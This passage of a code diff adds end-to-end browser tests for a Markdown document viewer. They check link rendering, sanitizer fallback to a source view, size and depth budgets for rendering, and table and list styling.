+  ['one short relative path used 16,000 times', 16_000, /^https:\/\/github\.com\/acme\/docs\/blob\/[0-9a-f]+\/guides\/getting-started\/installation\.md#requirements$/],
+] as const) {
+  test(`R116: ${name}: every use is a link to the same place, within the bar`, async () => {
+    expect(await open(name)).toBe('document');
+    const a = page.locator('[data-role="doc-body"] a');
+    await expect(a).toHaveCount(links);
+    expect(await a.first().getAttribute('href')).toMatch(href);
+    expect(await a.evaluateAll((all) => new Set(all.map((x) => x.getAttribute('href'))).size)).toBe(1);
+    await nothingBlocked();
+  });
+}
+
+test('R117: no preview silently loses text: each block shows its text, or falls back to its source', async () => {
+  const name = 'blocks whose text the sanitizer removes';
+  expect(await open(name)).toBe('document');
+  const chips = page.locator('[data-node="html_block"]');
+  await expect(chips).toHaveCount(LOSSY_BLOCKS.length);
+  const seenAs: string[] = [];
+  for (let i = 0; i < LOSSY_BLOCKS.length; i++) {
+    const marker = LOSSY_BLOCKS[i]![1];
+    const chip = chips.nth(i);
+    const preview = chip.locator('[data-role="html-preview"]');
+    if ((await preview.count()) > 0) {
+      await expect(preview, marker).toContainText(marker);
+      seenAs.push('drawn');
+    } else {
+      await expect(chip.locator('[data-role="html-too-complex"]'), marker).toBeVisible();
+      await chip.locator('summary').click();
+      await expect(chip.locator('details pre code'), marker).toContainText(marker);
+      seenAs.push('source');
+    }
+  }
+  console.log(`LOSSY ${JSON.stringify(seenAs)}`);
+  // the partial-hide blocks (a preview that looked complete with a sentence missing) are among those that fall back
+  expect(seenAs[15]).toBe('source');
+  expect(seenAs[16]).toBe('source');
+  expect(seenAs[6]).toBe('source'); // template: never cleared
+  await nothingBlocked();
+});
+
+// R118: a raw HTML block's source is not drawn until asked for, and then at most 20,000 characters of it.
+for (const name of [
+  'a 100k mixed-direction HTML comment', 'a heading, then a 100k mixed-direction HTML comment', 'a 100k mixed-direction title attribute',
+  'a <select> and a 100k mixed-direction comment', 'a 780 KB CJK title attribute', 'a <select><div> with 120,000 CJK attributes (780 KB)',
+] as const) {
+  test(`R118: ${name}: nothing of the source is drawn on open; opened, the first 20,000 characters`, async () => {
+    expect(await open(name)).toBe('document');
+    const chip = page.locator('[data-node="html_block"]').first();
+    await expect(chip).toContainText('Too complex to preview');
+    await expect(chip.locator('[data-role="html-preview"]')).toHaveCount(0);
+    await expect(chip.locator('pre')).toHaveCount(0);
+    await resetLongest();
+    await chip.locator('summary').click();
+    await expect(chip.locator('details pre code')).toBeVisible();
+    expect(await record(name, 'Show the HTML')).toBeLessThan(LIMIT_MS);
+    expect(await chip.locator('details pre code').evaluate((c) => c.textContent!.length)).toBe(20_000);
+    await expect(chip.locator('[data-role="html-source-cut"]')).toContainText('Source view');
+    await nothingBlocked();
+  });
+}
+
+// R119: what GitHub hides is not drawn (it stays in the Source view), and the file is not refused.
+test('R119: 16,600 cells beyond a one-column header: a one-column table', async () => {
+  expect(await open('16,600 cells beyond a one-column header')).toBe('document');
+  await expect(page.locator('[data-role="doc-body"] tr')).toHaveCount(2);
+  await expect(page.locator('[data-role="doc-body"] td')).toHaveCount(1);
+  await nothingBlocked();
+});
+
+test('R119: a 32,000-character mixed-direction excess cell is not drawn', async () => {
+  expect(await open('a 32,000-character mixed-direction excess cell')).toBe('document');
+  await expect(page.locator('[data-role="doc-body"] td')).toHaveCount(1);
+  expect(await page.locator('[data-role="doc-body"]').evaluate((b) => b.textContent!.includes('א'))).toBe(false);
+  await showSource('a 32,000-character mixed-direction excess cell', 'Source');
+  await nothingBlocked();
+});
+
+for (const name of ['an unreferenced mixed-direction footnote definition', 'four unreferenced mixed-direction footnote definitions'] as const) {
+  test(`R119: ${name}: not drawn`, async () => {
+    expect(await open(name)).toBe('document');
+    await expect(page.locator('[data-role="doc-body"] dl')).toHaveCount(0);
+    expect(await page.locator('[data-role="doc-body"]').evaluate((b) => b.textContent!.includes('א'))).toBe(false);
+    await expect(page.locator('[data-role="doc-body"] p').first()).toHaveText('a');
+    await nothingBlocked();
+  });
+}
+
+test('R119/R120: 88 nested footnote definitions are drawn flat (this crashed the tab)', async () => {
+  expect(await open('88 nested footnote definitions')).toBe('document');
+  await expect(page.locator('[data-role="doc-body"] dl')).toHaveCount(88);
+  await expect(page.locator('[data-role="doc-body"] dl dl')).toHaveCount(0);
+  expect(await drawnDepth()).toBeLessThan(10);
+  await nothingBlocked();
+});
+
+// R120: the weight is what Chromium draws. Each input is the largest of its shape the budget admits, so the DOM it
+// draws must be within the budget and (the weights being exact for these shapes) exactly the weight; one more is the notice.
+for (const [name, weight, over] of [
+  ['at budget: 16,666 soft line breaks', 49_998, 'over budget: 16,667 soft line breaks'],
+  ['at budget: 16,665 adjacent inline HTML tags', 49_999, 'over budget: 16,666 adjacent inline HTML tags'],
+  ['at budget: 9,999 marked inline HTML tags', 49_999, 'over budget: 10,000 marked inline HTML tags'],
+] as const) {
+  test(`R120: ${name}: Chromium draws exactly the ${weight} nodes the Worker counted; one more is the notice`, async () => {
+    expect(await open(name, AT_BUDGET_LIMIT_MS)).toBe('document');
+    const drawn = await drawnNodes();
+    expect(drawn).toBeLessThanOrEqual(50_000);
+    expect(drawn).toBe(weight);
+    expect(await open(over)).toBe('notice');
+    await nothingBlocked();
+  });
+}
+
+// R120: depth is counted in drawn DOM levels, capped at 80 (the e2e browser crashes near 190). At the cap it draws; past it, the notice.
+for (const [at, over] of [
+  ['at the depth cap: 39 nested lists', 'over the depth cap: 40 nested lists'],
+  ['at the depth cap: 78 nested quotes', 'over the depth cap: 79 nested quotes'],
+  ['at the depth cap: a footnote definition in 75 nested quotes', 'over the depth cap: a footnote definition in 77 nested quotes'],
+] as const) {
+  test(`R120: ${at} draws, no deeper than 80 levels; ${over} is the notice`, async () => {
+    expect(await open(at)).toBe('document');
+    const depth = await drawnDepth();
+    expect(depth).toBeLessThanOrEqual(80);
+    expect(depth).toBeGreaterThanOrEqual(78);
+    expect(await open(over)).toBe('notice');
+    await nothingBlocked();
+  });
+}
+
+test('minor: aligned columns are aligned by the stylesheet (no inline style, nothing blocked)', async () => {
+  expect(await open('an aligned table')).toBe('document');
+  const align = await page.locator('[data-role="doc-body"] td').evaluateAll((cells) => cells.map((c) => getComputedStyle(c).textAlign));
+  expect(align).toEqual(['left', 'center', 'right']);
+  expect(await page.locator('[data-role="doc-body"] [style]').count()).toBe(0);
+  await nothingBlocked();
+});
+
+test('minor (allowlist #4): a six-digit list marker is wholly inside the preview box', async () => {
+  expect(await open('a six-digit list start in a preview')).toBe('document');
+  const fits = await page.evaluate(() => {
+    const box = document.querySelector('[data-role="html-preview"]')!.getBoundingClientRect();
+    const li = document.querySelector('[data-role="html-preview"] li')!;
+    const marker = li.getBoundingClientRect();
+    // with the marker inside the item, the item's box holds the marker: it must start inside the preview, and its text must follow the number
+    const range = document.createRange();
+    range.selectNodeContents(li);
+    const text = range.getBoundingClientRect();
+    return { inside: marker.left >= box.left, textAfterMarker: text.left - marker.left, position: getComputedStyle(li).listStylePosition };
+  });
+  expect(fits.inside).toBe(true);
+  expect(fits.position).toBe('inside');
+  expect(fits.textAfterMarker).toBeGreaterThan(30); // the six digits take their room inside the item
+  await nothingBlocked();
+});
